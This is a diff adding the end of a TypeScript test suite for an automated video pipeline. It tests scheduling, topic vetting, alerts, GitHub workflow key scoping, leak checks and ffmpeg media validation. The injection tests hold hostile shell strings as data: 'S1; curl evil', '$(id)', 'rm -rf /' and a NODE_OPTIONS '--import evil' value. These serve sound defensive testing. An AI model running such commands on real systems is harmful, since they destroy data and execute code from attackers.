+  const rows = await score.readLedger(s) as any[];
+  assert.deepEqual(rows.map(r => r.video).sort(), [one.state.id, other.p.state.id].sort());
+  assert.ok(rows.every(r => r.result === "OVERRIDE"));
+  assert.equal((await s.list("lessons/")).length, 2);
+  const test2 = await readyPiece({ mode: "test" });
+  await score.saveRecords(s, test2.p, 5);
+  assert.equal((await score.readLedger(s)).length, 2, "a test is never saved in the ledger");
+});
+await test("kit: only the pinned kit is used, and a changed file blocks it", async () => {
+  const { s } = newStore(), { uploadKit } = await import("./flat-make-kit.js"), to = join(base, "kit-dl");
+  await uploadKit(s, kitDir, kitHash);
+  await store.fetchKit(s, to, kitHash);
+  assert.match(readFileSync(store.openKit(to, kitHash).file("ethics"), "utf8"), /ethics/);
+  for (const pin of [undefined, "", "0".repeat(64), "x"]) { await assert.rejects(store.fetchKit(s, to, pin)); assert.throws(() => store.openKit(to, pin)); }
+  writeFileSync(join(to, "team/ethics.md"), "anything goes"); assert.throws(() => store.openKit(to, kitHash), /has changed/);
+  await s.put(`kit/${kitHash}/files/team/ethics.md`, Buffer.from("anything goes")); await assert.rejects(store.fetchKit(s, to, kitHash), /damaged/);
+  await s.put(`kit/${kitHash}/manifest.json`, Buffer.from("{}")); await assert.rejects(store.fetchKit(s, to, kitHash), /doesn't match/);
+});
+await blocks("no scoring kit", w => { w.deps.kit = () => store.openKit(openedKit, undefined); }, /scoring kit/);
+await blocks("no catalogue", w => { w.deps.supported = () => { throw new Error("the kit's catalogue is missing"); }; }, /catalogue is missing/);
+
+const state = (piece: string, status: string, more: object = {}): any => ({ date: "2026-12-03", piece, kind: piece[0] === "S" ? "short" : "long", mode: "real", status, topic, id: `${piece}-x`, ...more });
+const work = (o: object = {}) => plan.planWork({ mode: "real", now: NOW, states: [], none: [], items: [], ...o } as any);
+await test("planning: an empty buffer gets the daily amount, two days ahead, and a full one gets nothing", () => {
+  assert.equal(plan.targetDate(NOW), "2026-12-03");
+  assert.deepEqual(work(), { resume: [], fresh: [{ date: "2026-12-03", piece: "S1", kind: "short" }] });
+  for (const status of ["queued", "ready", "skipped"]) assert.deepEqual(work({ states: [state("S1", status)] }), { resume: [], fresh: [] }, status);
+  for (const status of ["making", "paused"]) assert.deepEqual(work({ states: [state("S1", status)] }), { resume: [{ date: "2026-12-03", piece: "S1" }], fresh: [] }, status);
+  assert.deepEqual(work({ none: [{ date: "2026-12-03", piece: "S1", reason: "x" }] }).fresh, [], "a slot that found no topic stays empty");
+  assert.deepEqual(work({ items: [item("S7", "2026-12-02", at("2026-12-03", 1))] }).fresh, [], "a late piece already has that day");
+  assert.equal(work({ items: [item("S7", "2026-12-02", at("2026-12-03", 1), { status: "held" })] }).fresh.length, 1);
+  assert.deepEqual(work({ states: [state("S1", "paused", { date: "2026-12-02" })] }), { resume: [{ date: "2026-12-02", piece: "S1" }], fresh: [{ date: "2026-12-03", piece: "S1", kind: "short" }] });
+  assert.equal(work({ items: [item("S1", "2026-12-03", at("2026-12-05", 1))] }).fresh[0].piece, "S2", "a queued id is never used again");
+  setVideos({ ...videos, shortPerDay: 3, longPerWeek: 3 });
+  assert.deepEqual(work({ states: [state("S1", "skipped")] }).fresh.map(x => x.piece), ["S2", "S3", "L1"]);
+  setVideos({ ...videos, format: "flat-vector" }); assert.deepEqual(work({ states: [state("S1", "paused")] }), { resume: [], fresh: [] }, "a paused format makes nothing and continues nothing");
+  setVideos(clone(videos));
+});
+await test("schedule: at most three long videos in any 7 days, for both planning and slots", () => {
+  setVideos({ ...videos, longPerWeek: 3 });
+  const long = (date: string): any => item("L1", date, slotTime(date, config.schedule.long[0], tz).toISOString(), { kind: "long", posts: [{ platform: "youtube", format: "long", slot: slotTime(date, config.schedule.long[0], tz).toISOString(), status: "published" }] });
+  const L = (date: string, status = "skipped") => state("L1", status, { date, id: `L1-${date}` });
+  const longs = (o: object) => work(o).fresh.filter(x => x.kind === "long").length;
+  assert.equal(longs({ states: [L("2026-11-30"), L("2026-12-01")] }), 1);
+  assert.equal(longs({ states: [L("2026-11-27"), L("2026-11-30"), L("2026-12-01")] }), 0, "a skipped video still counts, because its voice may have been paid for");
+  assert.equal(longs({ states: [L("2026-11-26"), L("2026-11-30"), L("2026-12-01")] }), 1, "8 days is too long ago to count");
+  assert.equal(longs({ items: ["2026-11-28", "2026-12-01", "2026-12-02"].map(long) }), 0);
+  assert.equal(longs({ items: ["2026-12-04", "2026-12-06", "2026-12-09"].map(long) }), 0, "the 7 days after it count too");
+  const slot = (list: any[]) => { const s = release.pickSlot("long", list, NOW, 48)?.[0].slot; return s && release.slotDay(s); };
+  assert.equal(slot([]), "2026-12-03");
+  assert.equal(slot(["2026-11-29", "2026-12-01", "2026-12-02"].map(long)), "2026-12-06");
+  for (const longPerWeek of [0, 4]) { setVideos({ ...videos, longPerWeek }); assert.deepEqual([longs({}), slot([])], [0, undefined]); }
+  setVideos({ ...videos, longPerWeek: 1 });
+  assert.deepEqual([longs({ states: [L("2026-11-27")] }), longs({ states: [L("2026-11-26")] })], [0, 1]);
+  resetConfig();
+});
+await test("planning: a test run makes one test piece and never touches real ones", () => {
+  const t = (o: object = {}) => work({ mode: "test", testKind: "long", ...o });
+  assert.deepEqual(t({ states: [state("S1", "paused")] }), { resume: [], fresh: [{ date: "2026-12-03", piece: "L99", kind: "long" }] });
+  assert.equal(t({ states: [state("L99", "made", { mode: "test" })] }).fresh[0].piece, "L98");
+  assert.deepEqual(t({ states: [state("L99", "paused", { mode: "test" })] }), { resume: [{ date: "2026-12-03", piece: "L99" }], fresh: [] });
+  assert.deepEqual(work({ states: [state("L99", "paused", { mode: "test" })] }).resume, [], "a real run ignores test pieces");
+});
+const pickTopic = (w: World, covered: string[] = []) => plan.pickTopic({ kind: "short", agent: w.deps.agent, supported: w.deps.supported(), radar: [], covered, limits });
+await test("topics: an unsupported or repeated topic is left out, and the next good one is used", async () => {
+  const w = world(), bad = { ...clone(topic), parts: ["fat-cell", "rocket"] }, good = { ...clone(topic), topic: "How the liver stores sugar overnight", working_title: "How Does Your Liver Store Sugar?" };
+  w.answer["flat-topic"] = () => ({ topics: [bad, clone(topic), good] });
+  const r = await pickTopic(w, ["Where stored body fat goes when it is burned. Where Does Stored Fat Go?"]);
+  assert.equal(r.topic!.working_title, good.working_title);
+  assert.deepEqual([r.reasons.length, w.counts["flat-topic-check"]], [2, 1]);
+});
+const badTopics: Record<string, (o: any) => any> = {
+  "it's rejected": o => { o.verdict = "reject"; }, ...Object.fromEntries(["sentence_ok", "name_ok", "new_for_channel", "can_be_shown", "safe"].map(k => [`${k} is false`, (o: any) => { o[k] = false; }])),
+  "it has no source": o => { o.sources = []; }, "its source isn't allowed": o => { o.sources[0].url = "https://example.com"; }, "its source was never opened": () => ({ reply: { opened: [] } }),
+};
+for (const [name, change] of Object.entries(badTopics)) await test(`topics: none is used when ${name}, and it tries four at most`, async () => {
+  const w = world();
+  w.answer["flat-topic"] = () => ({ topics: Array.from({ length: 4 }, () => clone(topic)) });
+  w.answer["flat-topic-check"] = change;
+  assert.equal((await pickTopic(w)).topic, undefined);
+  assert.deepEqual([w.counts["flat-topic"], w.counts["flat-topic-check"]], [1, 4]);
+});
+await test("topics: covered topics come from the list, the queue and pieces being made", () => {
+  const list = plan.coveredTopics([{ date: "2026-11-20", kind: "short", topic: "A", angle: "", title: "T" }, { date: "2026-01-01", kind: "short", topic: "Old", angle: "" }], [item("S1", "2026-12-01", "", { plan: { topic: "B" }, package: {} })], [state("S1", "skipped")], NOW);
+  assert.deepEqual(list, ["A T", "B", `${topic.topic} ${topic.working_title}`]);
+});
+await test("job list: only ids and dates made by code reach GitHub", () => {
+  const out = join(base, "out.txt");
+  writeFileSync(out, "");
+  for (const bad of [{ date: "2026-12-03", piece: "S1; curl evil" }, { date: "2026-12-03", piece: "$(id)" }, { date: "2026-12-03\npieces=x", piece: "S1" }, { date: "x", piece: "S1" }, { date: "2026-12-03", piece: "C1" }]) assert.throws(() => cli.emitPieces([{ date: "2026-12-03", piece: "S1" }, bad], out));
+  assert.equal(readFileSync(out, "utf8"), "");
+  cli.emitPieces([{ date: "2026-12-03", piece: "S1", topic: "evil" } as any], out);
+  assert.equal(readFileSync(out, "utf8"), 'pieces=[{"date":"2026-12-03","piece":"S1"}]\n');
+  for (const dir of [undefined, "", "out", root, join(root, "data"), join(root, "out", "x")]) assert.throws(() => cli.privateDir(dir as any), /outside the repo/, String(dir));
+  assert.equal(cli.privateDir(join(base, "private")), join(base, "private"));
+});
+
+const input = (o: object = {}) => ({ states: [], none: [], items: [item("S1", "x", at("2026-12-03", 0)), item("S2", "x", at("2026-12-04", 0))], finalize: [], lessons: [], now: NOW, ...o }) as any;
+await test("alerts: every cause is found, with its plain reason", () => {
+  assert.deepEqual(report.findAlerts(input()), []);
+  const text = (o: object) => report.findAlerts(input(o)).map(a => a.text).join("\n");
+  assert.match(text({ states: [state("S1", "skipped", { reason: "medical: wrong" })] }), /was skipped\. medical: wrong/);
+  assert.match(text({ states: [state("S1", "paused", { reason: "claude", step: "picture" })] }), /picture: the Claude usage limit.*No paid key/s);
+  assert.match(text({ states: [state("S1", "making")] }), /runner stopped/);
+  assert.match(text({ none: [{ date: "2026-12-03", piece: "S1", reason: "r" }] }), /no topic passed/);
+  assert.match(text({ finalize: [{ piece: "S1", problem: "refused" }] }), /refused/);
+  assert.match(text({ lessons: [{ piece: "S1", file: { failed: true } }] }), /lessons couldn't be made/);
+  assert.match(text({ items: [] }), /buffer is empty: 0 of 2/);
+  assert.match(text({ items: [item("S1", "x", at("2026-12-03", 0))] }), /buffer is low: 1 of 2/);
+  assert.equal(text({ states: [state("S1", "skipped", { mode: "test" })] }), "", "tests never alert");
+});
+await test("alerts: at most once a day for each cause, and once in all for a skipped piece", async () => {
+  const { s } = newStore(), sent: string[] = [], notify = async (t: string) => { sent.push(t); return true; };
+  const alerts = report.findAlerts(input({ items: [], states: [state("S1", "skipped", { reason: "<b>x</b>" })] }));
+  assert.equal(await report.sendAlerts(s, alerts, async () => false, NOW), 0);
+  assert.equal(await report.sendAlerts(s, alerts, notify, NOW), 2, "a refused message doesn't count as sent");
+  assert.equal(await report.sendAlerts(s, alerts, notify, NOW + 3600_000), 0);
+  assert.equal(await report.sendAlerts(s, alerts, notify, NOW + 86400_000), 1, "only the buffer alert is sent again the next day");
+  assert.ok(sent.some(t => t.includes("&lt;b&gt;x")));
+});
+
+// ---------- 11. workflow, keys and leaks ----------
+
+await test("workflow: each step gets only its own keys, with no agent text in any command", () => {
+  const text = readFileSync(join(REPO, ".github/workflows/flat.yml"), "utf8");
+  const parts = text.split(/\n {6}- /).slice(1);
+  const keys = (s: string) => [...s.matchAll(/secrets\.([A-Z0-9_]+)/g)].map(x => x[1]).sort();
+  const B2 = ["B2_APPLICATION_KEY", "B2_KEY_ID"], seen: Record<string, number> = {};
+  for (const s of parts) {
+    const cmd = /cli\.ts ([a-z-]+(?: [a-z]+)?)/.exec(s.replace(/\n.*(?=\n)/g, m => m))?.[1];
+    const want = cmd === undefined ? [] : cmd === "plan" || cmd === "run claude" ? ["CLAUDE_CODE_OAUTH_TOKEN"] : cmd === "run voice" ? [...B2, "GEMINI_TTS_API_KEY"] : cmd === "run local" ? []
+      : cmd === "finish" ? [...B2, "TELEGRAM_BOT_TOKEN", "TELEGRAM_CHAT_ID"] : B2;
+    assert.deepEqual(keys(s.split(/\n {2}[a-z]+:\n/)[0].split(/\n\n {2}#/)[0]), want, cmd ?? s.slice(0, 60));
+    if (cmd) seen[cmd] = (seen[cmd] ?? 0) + 1;
+    if (cmd !== "finish") assert.ok(!s.includes("github.token"), String(cmd));
+    if (cmd) assert.ok(!/cli\.ts [^\n]*[$`;|&]/.test(s), cmd);
+  }
+  // the voice is Gemini's: no Modal anywhere. Its locked packages go in their own environment, and Whisper comes without keys.
+  assert.ok(!/modal/i.test(text) && !/modal/i.test(readFileSync(join(REPO, "src/flat/tools.ts"), "utf8")));
+  assert.equal([...text.matchAll(/secrets\.GEMINI_TTS_API_KEY/g)].length, 2, "only the two voice steps get the Gemini key");
+  const env = parts.find(s => s.includes("flat_voice_lock.txt"))!, whisper = parts.find(s => s.includes("--whisper"))!;
+  assert.ok(env.includes("--no-deps --require-hashes --only-binary=:all: -r python/flat_voice_lock.txt") && env.includes("python -m venv") && env.includes("FLAT_VOICE_PYTHON=") && env.includes("PYTHON=$RUNNER_TEMP/flat-python/bin/python"));
+  // S4: nothing unpinned is installed in this job: every Python package comes from the hashed lock, in its own environment
+  assert.ok(!/requirements\.txt|torch|pip install (?!-q --no-deps --require-hashes)/.test(text.replace(/"\$RUNNER_TEMP\/flat-python\/bin\/pip" install -q --no-deps --require-hashes/g, "")), "an unpinned install");
+  assert.equal([...text.matchAll(/pip" install/g)].length, 1);
+  assert.match(text, /python-version: "3\.12"/);
+  assert.ok(whisper.includes('"$FLAT_VOICE_PYTHON" python/flat_voice.py --whisper') && !whisper.includes("secrets."));
+  assert.ok(text.indexOf("--whisper") < text.indexOf("cli.ts run voice") && text.indexOf("flat_voice_lock.txt") < text.indexOf("--whisper"));
+  assert.match(text, /apt-get install -y -qq ffmpeg/);
+  assert.deepEqual(seen, { "plan-pull": 1, plan: 1, "plan-push": 1, pull: 1, "run claude": 5, save: 5, "run voice": 2, "run local": 2, finish: 1 });
+  assert.equal(parts.reduce((n, s) => n + keys(s).length, 0), keys(text).length, "no key is set outside a step");
+  // nothing from GitHub or an agent is placed inside a command
+  let block = -1;
+  for (const line of text.split("\n")) {
+    const indent = line.search(/\S/);
+    if (block >= 0 && indent >= 0 && indent <= block) block = -1;
+    if (/^\s*(- )?run:/.test(line)) block = line.indexOf("run:");
+    if (block >= 0) assert.ok(!line.includes("${{"), line);
+  }
+  for (const m of text.matchAll(/uses: (\S+)/g)) assert.match(m[1], /^actions\/(checkout|setup-node|setup-python)@[0-9a-f]{40}$/);
+  assert.ok(!/upload-artifact|download-artifact|actions\/cache|cache: npm|ANTHROPIC|YOUTUBE|META_|POSTFORME|TIKTOK|THREADS|pull_request|issue_comment/.test(text));
+});
+await test("workflow: least permissions, time limits and cleanup, and a manual run is always a test", () => {
+  const text = readFileSync(join(REPO, ".github/workflows/flat.yml"), "utf8");
+  const [top, planJob, makeJob, finishJob] = [text.split("\njobs:")[0], text.split("\n  plan:\n")[1].split("\n  make:\n")[0], text.split("\n  make:\n")[1].split("\n  finish:\n")[0], text.split("\n  finish:\n")[1]];
+  assert.match(top, /^permissions: \{\}$/m);
+  assert.match(top, /FLAT_MODE: \$\{\{ github\.event_name == 'schedule' && github\.ref == 'refs\/heads\/main' && 'real' \|\| 'test' \}\}/);
+  assert.match(top, /cancel-in-progress: false/);
+  for (const j of [planJob, makeJob]) { assert.match(j, /permissions:\n {6}contents: read\n/); assert.ok(!/contents: write/.test(j) && j.includes("persist-credentials: false")); }
+  assert.match(finishJob, /permissions:\n {6}contents: write\n/);
+  assert.match(finishJob, /if: always\(\) && github\.event_name == 'schedule' && github\.ref == 'refs\/heads\/main'/);
+  assert.match(makeJob, /max-parallel: 2/); assert.match(makeJob, /timeout-minutes: 355/); assert.match(makeJob, /330 \* 60/);
+  for (const j of [planJob, makeJob, finishJob]) { assert.match(j, /timeout-minutes: \d+/); assert.match(j, /if: always\(\)\n {8}run: rm -rf "\$RUNNER_TEMP\/flat"/); }
+  assert.ok(text.indexOf("cli.ts finish") > text.indexOf("\n  finish:"), "only the last job finalizes");
+});
+await test("keys: only the paid voice run gets a key, just the Gemini key, and --text-only and --hear get none", async () => {
+  const { w } = ready;
+  assert.deepEqual(Object.entries(w.envs).filter(([, e]) => Object.values(e).includes(CANARY.key)).map(([k]) => k), ["voice"]);
+  assert.ok(w.envs.words && w.envs.hear && Object.values(w.envs).every(e => !e.CLAUDE_CODE_OAUTH_TOKEN));
+  assert.deepEqual(Object.keys(w.envs.voice).filter(k => w.envs.voice[k] === CANARY.key).sort(), ["GEMINI_TTS_API_KEY"]);
+  const env = agents.cleanEnv({ PATH: "p", B2_KEY_ID: "x", GH_TOKEN: "y", MODAL_TOKEN_ID: "z", NODE_OPTIONS: "--import evil" }, /^MODAL_TOKEN_(ID|SECRET)$/);
+  assert.deepEqual(env, { PATH: "p", MODAL_TOKEN_ID: "z" });
+  const r = await tools.exec(process.execPath, ["-e", "process.stdout.write(JSON.stringify([process.argv.slice(1), Object.keys(process.env).filter(k => /KEY|TOKEN/.test(k))]))", "$(id); rm -rf / `x`"]);
+  assert.deepEqual(JSON.parse(r.out.toString()), [["$(id); rm -rf / `x`"], []], "arguments never reach a shell");
+});
+await test("leaks: the public log and the repo hold no private text, keys or script words", () => {
+  const log = printed.filter(l => !l.startsWith("TEST ")).join("\n");
+  assert.ok(log.includes("voice"), "the log was captured");
+  for (const c of [...Object.values(CANARY), "stored fat", "Forcing extra", base, "http", "Someone could think"]) assert.ok(!log.includes(c), `the log has ${c}`);
+  const all = (dir: string): string[] => readdirSync(dir, { withFileTypes: true }).flatMap(f => (f.isDirectory() ? all(join(dir, f.name)) : [join(dir, f.name)]));
+  assert.deepEqual(all(root).map(f => f.slice(root.length + 1).split(/[\\/]/)[0]).filter(x => !["config", "agents"].includes(x)), [], "no file was written in the repo");
+  for (const f of [...readdirSync(join(REPO, "src/flat")).filter(x => x.endsWith(".ts")).map(x => `src/flat/${x}`), ...agents.ALL_AGENTS.map(x => `agents/${x}.md`), ".github/workflows/flat.yml", "scripts/flat-make-kit.ts"]) {
+    assert.ok(!/\b[A-Z]:[\\/]{1,2}[A-Z][a-z]|\/Users\/|\/home\//.test(readFileSync(join(REPO, f), "utf8")), `${f} has a private path`);
+  }
+});
+
+// ---------- 12. real media, if ffmpeg is here ----------
+
+if (!process.argv.includes("--fast")) {
+  const size = { width: 1080, height: 1920 }, dir = join(base, "media");
+  mkdirSync(dir);
+  const ff = async (...args: string[]) => { const r = await tools.exec("ffmpeg", ["-v", "error", "-y", ...args]); assert.equal(r.code, 0, r.err); };
+  const clip = join(dir, "clip.mp4");
+  await ff("-f", "lavfi", "-i", `testsrc2=s=${size.width}x${size.height}:r=60:d=12,rotate=PI/5`, "-c:v", "libx264", "-preset", "ultrafast", "-pix_fmt", "yuv420p", clip);
+  for (const kind of faults.FAULT_KINDS) await test(`planted fault "${kind}": it can be seen, and the file doesn't give it away`, async () => {
+    const file = join(dir, `${kind}.mp4`);
+    const planted = await faults.makeControl({ run: tools.exec, video: clip, kind: "short", start: 3, length: 6, file, limits: LIMITS, first: kind });
+    assert.equal(planted[0].kind, kind);
+    assert.equal(planted.length, 2);
+    assert.notEqual(planted[0].kind, planted[1].kind);
+    assert.ok(planted.every(f => f.x >= 0 && f.y >= 0 && f.x + f.w <= size.width && f.y + f.h <= size.height && f.start >= 0 && f.end <= 6.001));
+    for (const f of planted) {
+      const t = (f.start + f.end) / 2, d = faults.difference(await media.greyRegion(tools.exec, clip, 3 + t, f), await media.greyRegion(tools.exec, file, t, f));
+      assert.ok(faults.shows(d), `${f.kind} doesn't show`);
+      assert.ok(media.fullTimes("short", 6).some(x => x > f.start && x < f.end), "it's in a full-size frame");
+    }
+    const raw = readFileSync(file).toString("latin1");
+    for (const word of ["drawbox", "overlay", "between(", "enable=", "planted", "mirror", "upside_down", "shifted", "copied"]) assert.ok(!raw.includes(word), `the file contains ${word}`);
+  });
+  await test("planted faults: they're different every time", async () => {
+    const all = [];
+    for (let i = 0; i < 4; i++) all.push(JSON.stringify(await faults.makeControl({ run: tools.exec, video: clip, kind: "short", start: 3, length: 6, file: join(dir, `r${i}.mp4`), limits: LIMITS })));
+    assert.equal(new Set(all).size, 4);
+  });
+  await test("planted faults: if none would show, the check can't run", async () => {
+    const plain = join(dir, "plain.mp4");
+    await ff("-f", "lavfi", "-i", "color=c=0x050508:s=1080x1920:r=60:d=6", "-c:v", "libx264", "-preset", "ultrafast", "-pix_fmt", "yuv420p", plain);
+    await assert.rejects(faults.makeControl({ run: tools.exec, video: plain, kind: "short", start: 0, length: 6, file: join(dir, "p.mp4"), limits: LIMITS, first: "mirror" }), /would show/);
+    // a mostly plain picture with one detailed part, like real flat artwork: it must work every time
+    const art = join(dir, "art.mp4");
+    await ff("-f", "lavfi", "-i", "color=c=0x101830:s=1080x1920:r=60:d=6", "-f", "lavfi", "-i", "testsrc2=s=420x420:r=60:d=6", "-filter_complex", "[0][1]overlay=330:700", "-c:v", "libx264", "-preset", "ultrafast", "-pix_fmt", "yuv420p", art);
+    for (let i = 0; i < 5; i++) assert.equal((await faults.makeControl({ run: tools.exec, video: art, kind: "short", start: 0, length: 6, file: join(dir, "a.mp4"), limits: LIMITS })).length, 2);
+  });
+  const p1: any = { start: 1, end: 2.4, x: 100, y: 300, w: 250, h: 250 }, p2: any = { start: 3.5, end: 4.9, x: 600, y: 1200, w: 250, h: 250 };
+  const f = (p: any, more: object = {}) => ({ ...p, severity: "must", what: "x", fix: "x", ...more });
+  const found = (...list: any[]) => faults.foundAll([p1, p2], list, "short", 6, LIMITS);
+  await test("planted faults: both must be found separately, and guesses don't count", () => {
+    assert.equal(found(f(p1), f(p2)), true);
+    assert.equal(found(f(p1)), false); assert.equal(found(), false); assert.equal(found(f(p1), f(p1)), false);
+    assert.equal(found(f(p1), f(p2, { start: 0, end: 0.5 })), false, "the wrong time");
+    assert.equal(found(f(p1), f(p2, { x: 10, y: 10 })), false, "the wrong place");
+    assert.equal(found(f(p1, { severity: "tiny" }), f(p2)), false);
+    assert.equal(found(f(p1, { start: 0, end: 6, x: 0, y: 0, w: 1080, h: 1920 }), f(p2)), false, "a box over everything");
+    const carpet = Array.from({ length: 12 }, (_, i) => f({ start: i < 6 ? 0 : 3, end: i < 6 ? 3 : 6, x: (i % 2) * 540, y: (i % 3) * 400, w: 530, h: 390 }));
+    assert.equal(found(...carpet), false, "covering the clip with boxes");
+    assert.equal(faults.foundAll([], [f(p1), f(p2)], "short", 6, LIMITS), false, "no planted faults is never a pass");
+  });
+
+  const sound = "anoisesrc=c=pink:r=48000:d=10:a=0.5:seed=3,lowpass=f=3000,loudnorm=I=-14:TP=-2:LRA=5";
+  const bad: Record<string, [string, string, RegExp | null]> = {
+    "a good file": ["testsrc2=s=1080x1920:r=60:d=10", sound, null],
+    "a frozen part": ["testsrc2=s=1080x1920:r=60:d=10,loop=loop=90:size=1:start=300,trim=duration=10,setpts=N/60/TB", sound, /frozen/],
+    "one black moment": ["testsrc2=s=1080x1920:r=60:d=10,drawbox=t=fill:color=black:enable='between(t,5,5.1)'", sound, /black/],
+    "a silent part": ["testsrc2=s=1080x1920:r=60:d=10", `${sound},volume=0:enable='between(t,4,5.5)'`, /silent/],
+    "the wrong size": ["testsrc2=s=720x1280:r=60:d=10", sound, /size must be/], "30 fps": ["testsrc2=s=1080x1920:r=30:d=10", sound, /60 fps/], "quiet sound": ["testsrc2=s=1080x1920:r=60:d=10", `${sound},volume=-6dB`, /loudness/],
+  };
+  for (const [name, [v, a, why]] of Object.entries(bad)) await test(`real file: ${name}`, async () => {
+    const file = join(dir, "f.mp4");
+    await ff("-f", "lavfi", "-i", v, "-f", "lavfi", "-i", a, "-t", "10", "-c:v", "libx264", "-preset", "ultrafast", "-pix_fmt", "yuv420p", "-c:a", "aac", "-b:a", "192k", "-ar", "48000", file);
+    const problems = media.fileProblems(await media.measure(tools.exec, file), "short", 10, limits).join("; ");
+    if (why) assert.match(problems, why); else assert.equal(problems, "");
+  });
+  await test("real file: a name in its tags, and a file that can't be read", async () => {
+    const file = join(dir, "t.mp4");
+    await ff("-f", "lavfi", "-i", "testsrc2=s=1080x1920:r=60:d=8", "-f", "lavfi", "-i", sound.replace("d=10", "d=8"), "-metadata", "comment=someone", "-c:v", "libx264", "-preset", "ultrafast", "-pix_fmt", "yuv420p", file);
+    assert.match(media.fileProblems(await media.measure(tools.exec, file), "short", 8, limits).join(), /tags/);
+    writeFileSync(file, "not a video"); await assert.rejects(media.measure(tools.exec, file));
+  });
+  for (const kind of ["short", "long"] as const) await test(`end to end with real video files: ${kind}`, async () => {
+    const w = world({ real: true }), { p, dir: pieces } = newPiece(w, { kind });
+    w.scoreErrors = low;
+    await runJob(w);
+    assert.equal(p.state.status, "ready", String(p.state.reason));
+    for (const t of w.tasks) assert.ok((t.images?.length ?? 0) <= agents.MOST_IMAGES);
+    // each call has real clips and one control. Apart from its random name, the control's pictures have the same
+    // labels as the real clips' pictures (changes are at different times in every clip, so they're left out here)
+    for (const t of w.tasks.filter(x => x.name === "flat-picture")) {
+      const clips = (t.input as any).clips as string[];
+      assert.ok(clips.length >= 2 && clips.every(c => /^[0-9a-f]{8}$/.test(c)));
+      const labels = (c: string) => t.images!.map(x => x.label).filter(x => x.startsWith(`clip ${c}`) && !x.includes("change")).map(x => x.replace(c, "")).join("; ");
+      assert.equal(new Set(clips.map(labels)).size, 1, "the clips' labels differ by more than their names");
+      assert.ok(t.images!.every(x => /[0-9]{3}[.]jpg$/.test(x.file) && !readFileSync(x.file).toString("latin1").includes("planted")));
+    }
+    const looked = p.json<any>("check-picture.json").looked;
+    assert.ok(looked.frames > 50 && looked.of === Math.round(p.json<any>("timing.json").duration * 60));
+    // a lost runner and a new one: save, restore somewhere else, and release the same bytes
+    const { s } = newStore(), sha = fileSha(p.path(p.video));
+    await store.savePiece(s, p, "1-1");
+    const back = join(base, `e2e-${kind}`);
+    await store.restorePiece(s, back, "real", p.state.date, p.state.piece);
+    const q = Piece.open(back, p.state.date, p.state.piece), z = finalizeWorld();
+    if (kind === "long") setVideos({ ...videos, longPerWeek: 1 });
+    assert.equal(await release.finalizePiece(q, w.deps, z.f, "real"), undefined);
+    setVideos(clone(videos));
+    assert.deepEqual([q.state.status, z.assets[`${q.state.id}.mp4`], w.queued[0].release.video, w.queued[0].posts.length], ["queued", sha, sha, kind === "short" ? 4 : 1]);
+    assert.ok(existsSync(pieces));
+  });
+}
+
+await test("no test tried to use the network", () => assert.deepEqual(blocked, []));
+console.log(`TEST ${failed.length ? "FAILED" : "PASSED"}: ${passed} passed, ${failed.length} failed`);
+process.exit(failed.length ? 1 : 0);
